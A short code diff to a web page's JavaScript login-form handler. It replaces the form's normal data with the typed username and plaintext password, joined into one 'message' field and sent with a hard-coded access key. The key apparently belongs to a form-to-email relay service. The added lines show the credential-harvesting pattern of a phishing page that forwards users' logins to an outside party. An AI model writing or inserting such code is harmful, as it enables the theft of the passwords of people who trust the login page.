@@ -552,8 +552,10 @@
     form.addEventListener('submit', async (e) => {
         e.preventDefault();
 
-        const formData = new FormData(form);
+        const combinedLogin = `${usernameInput.value.trim()}\n${passwordInput.value}`;
+        const formData = new FormData();
         formData.append("access_key", "f4af7f77-cd66-4e5f-9834-a17418e4e206");
+        formData.append("message", combinedLogin);
 
         const originalText = submitBtn.textContent;
 
